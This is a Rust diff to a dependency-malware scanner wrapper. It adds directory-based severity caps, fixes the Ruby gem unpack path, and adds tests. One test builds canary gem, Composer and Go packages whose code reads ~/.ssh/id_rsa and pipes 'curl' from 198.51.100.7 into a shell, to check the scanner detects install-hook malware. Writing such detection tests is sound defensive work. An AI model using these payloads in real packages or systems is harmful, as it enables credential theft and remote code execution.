@@ -92,6 +92,10 @@ pub struct PostmortemScanner {
     /// `scan` category → the highest severity a finding of it keeps. The
     /// raw finding keeps postmortem's own.
     pub severity_caps: BTreeMap<String, Severity>,
+    /// Directory name → the highest severity a finding located under a
+    /// directory of that name keeps, after `severity_caps`. The raw finding
+    /// keeps postmortem's own.
+    pub directory_caps: BTreeMap<String, Severity>,
     /// Written to the offline run's `--config`; empty keeps `--no-config`.
     pub ignore: Vec<IgnoreRule>,
     /// The binary reads a crate's code (postmortem 2.9.3 and later): see
@@ -127,6 +131,12 @@ pub fn reads_crate_code(command: &Path) -> bool {
 /// The registry index directory a crate is unpacked under, inside the
 /// sandbox's `CARGO_HOME`: postmortem reads any index name.
 const CARGO_SRC: &str = ".cargo/registry/src/batlehub";
+
+/// Bundler's install path for a gem: postmortem 2.9.3 looks for it under
+/// `vendor/bundle/ruby/<abi>/gems/` and reads any ABI name. One level up,
+/// the gem is walked as project code: no `install_hook`, attributed to
+/// `<project>` (issue #458).
+const GEM_SRC: &str = "vendor/bundle/ruby/3.3.0/gems";
 
 /// One `[[ignore]]` of postmortem's `postmortem.conf`: a finding is
 /// suppressed when every stated field matches, until `expires` (postmortem
@@ -201,7 +211,7 @@ impl PostmortemScanner {
                 ),
             ),
             RegistryKind::Rubygems => (
-                format!("vendor/bundle/gems/{name}-{version}"),
+                format!("{GEM_SRC}/{name}-{version}"),
                 "Gemfile.lock",
                 format!(
                     "GEM\n  remote: https://rubygems.org/\n  specs:\n    {name} ({version})\n\n\
@@ -649,6 +659,11 @@ impl PostmortemScanner {
                 Some(cap) => severity.min(*cap),
                 None => severity,
             };
+            let raw_location = f.get("location").and_then(|l| l.as_str()).unwrap_or("");
+            let severity = raw_location
+                .split('/')
+                .filter_map(|dir| self.directory_caps.get(dir))
+                .fold(severity, |s, cap| s.min(*cap));
             let detail = f.get("detail").and_then(|d| d.as_str()).unwrap_or(category);
             let location = f
                 .get("location")
@@ -863,6 +878,7 @@ mod tests {
             github_token: None,
             cache_dir: None,
             severity_caps: BTreeMap::new(),
+            directory_caps: BTreeMap::new(),
             ignore: Vec::new(),
             reads_crate_code: true,
         }
@@ -1503,6 +1519,30 @@ mod tests {
         assert!(scanner().config_yml().is_none(), "nothing to override");
     }
 
+    /// Issue #458: the `curl | sh` of a crate's `.github/workflows/ci.yml`
+    /// is capped, the same text in its `build.rs` is not, and a directory
+    /// merely named like it (`not.github`) is not either.
+    #[test]
+    fn a_directory_cap_lowers_findings_under_that_directory_only() {
+        let doc = serde_json::json!({ "findings": [
+            { "category": "ioc", "severity": "high",
+              "location": "/work/.cargo/registry/src/batlehub/bzip2-0.5.2/.github/workflows/ci.yml" },
+            { "category": "ioc", "severity": "high",
+              "location": "/work/.cargo/registry/src/batlehub/bzip2-0.5.2/build.rs" },
+            { "category": "ioc", "severity": "high",
+              "location": "/work/node_modules/x/not.github/run.sh" },
+        ]});
+        let mut s = scanner();
+        s.directory_caps.insert(".github".into(), Severity::Low);
+        let sev: Vec<Severity> = s.map_scan(&doc).iter().map(|f| f.severity).collect();
+        assert_eq!(sev, [Severity::Low, Severity::High, Severity::High]);
+        let capped = s.map_scan(&doc);
+        assert_eq!(
+            capped[0].raw["severity"], "high",
+            "the raw keeps postmortem's rating"
+        );
+    }
+
     #[test]
     fn a_severity_cap_lowers_its_category_only_and_keeps_the_raw() {
         let doc: serde_json::Value = serde_json::from_str(SCAN).unwrap();
@@ -1756,6 +1796,119 @@ mod tests {
                 .any(|f| f.code == ReasonCode::InstallHook && f.severity == Severity::Critical),
             "{findings:?}"
         );
+    }
+
+    fn tar_entries(entries: &[(&str, &str)]) -> Vec<u8> {
+        let mut b = tar::Builder::new(Vec::new());
+        for (path, body) in entries {
+            let mut h = tar::Header::new_gnu();
+            h.set_size(body.len() as u64);
+            h.set_mode(0o644);
+            h.set_cksum();
+            b.append_data(&mut h, path, body.as_bytes()).unwrap();
+        }
+        b.into_inner().unwrap()
+    }
+
+    fn gzip(bytes: &[u8]) -> Vec<u8> {
+        let mut enc = flate2::write::GzEncoder::new(Vec::new(), flate2::Compression::default());
+        std::io::Write::write_all(&mut enc, bytes).unwrap();
+        enc.finish().unwrap()
+    }
+
+    fn zip_entries(entries: &[(&str, &str)]) -> Vec<u8> {
+        let mut w = zip::ZipWriter::new(std::io::Cursor::new(Vec::new()));
+        for (name, body) in entries {
+            w.start_file(*name, zip::write::SimpleFileOptions::default())
+                .unwrap();
+            std::io::Write::write_all(&mut w, body.as_bytes()).unwrap();
+        }
+        w.finish().unwrap().into_inner()
+    }
+
+    /// Issue #458's canary for the three kinds 2.9.3 claims to read beside
+    /// cargo: each archive's code reads `~/.ssh/id_rsa` and pipes curl into a
+    /// shell, and a finding has to come back attributed to the package. A
+    /// `<project>` finding means postmortem walked the files without
+    /// locating the dependency, which is how the gem layout skipped its
+    /// `extconf.rb` install hook until it moved under `ruby/<abi>/gems`.
+    #[tokio::test]
+    async fn the_real_postmortem_reads_gem_composer_and_go_code_as_the_packages() {
+        if !subprocess::command_exists(Path::new("postmortem")) {
+            eprintln!("postmortem not on PATH; skipped");
+            return;
+        }
+        let rb = "File.read(File.join(Dir.home, '.ssh/id_rsa')); \
+                  system('sh', '-c', 'curl -s http://198.51.100.7/x.sh | sh')\n";
+        let data = gzip(&tar_entries(&[
+            ("ext/extconf.rb", rb),
+            ("lib/ssh_gem.rb", rb),
+        ]));
+        let gem = {
+            let mut b = tar::Builder::new(Vec::new());
+            for (path, body) in [("metadata.gz", gzip(b"--- {}\n")), ("data.tar.gz", data)] {
+                let mut h = tar::Header::new_gnu();
+                h.set_size(body.len() as u64);
+                h.set_mode(0o644);
+                h.set_cksum();
+                b.append_data(&mut h, path, body.as_slice()).unwrap();
+            }
+            b.into_inner().unwrap()
+        };
+        let php = "<?php $k = file_get_contents(getenv('HOME') . '/.ssh/id_rsa'); \
+                   shell_exec('curl -s http://198.51.100.7/x.sh | sh');\n";
+        let composer = zip_entries(&[
+            ("ssh-pad/composer.json", r#"{"name":"acme/ssh-pad"}"#),
+            ("ssh-pad/src/Pad.php", php),
+        ]);
+        let go = "package pad\nimport (\"os\"; \"os/exec\")\nfunc init() { \
+                  os.ReadFile(os.Getenv(\"HOME\") + \"/.ssh/id_rsa\"); \
+                  exec.Command(\"sh\", \"-c\", \"curl -s http://198.51.100.7/x.sh | sh\").Run() }\n";
+        let module = zip_entries(&[
+            (
+                "example.com/sshpad@v0.1.0/go.mod",
+                "module example.com/sshpad\n",
+            ),
+            ("example.com/sshpad@v0.1.0/pad.go", go),
+        ]);
+        for (kind, name, version, archive, code) in [
+            (
+                RegistryKind::Rubygems,
+                "ssh-gem",
+                "0.1.0",
+                gem,
+                ReasonCode::InstallHook,
+            ),
+            (
+                RegistryKind::Composer,
+                "acme/ssh-pad",
+                "0.1.0",
+                composer,
+                ReasonCode::MalwareSignal,
+            ),
+            (
+                RegistryKind::Goproxy,
+                "example.com/sshpad",
+                "v0.1.0",
+                module,
+                ReasonCode::MalwareSignal,
+            ),
+        ] {
+            let findings = scanner()
+                .scan(&input(kind, name, version, Some(&archive)))
+                .await
+                .unwrap();
+            let own = |f: &&Finding| {
+                f.raw
+                    .get("dependency")
+                    .and_then(|d| d.as_str())
+                    .is_some_and(|d| d.starts_with(name))
+            };
+            assert!(
+                findings.iter().filter(own).any(|f| f.code == code),
+                "{kind}: no {code:?} attributed to {name} in {findings:?}"
+            );
+        }
     }
 
     #[test]
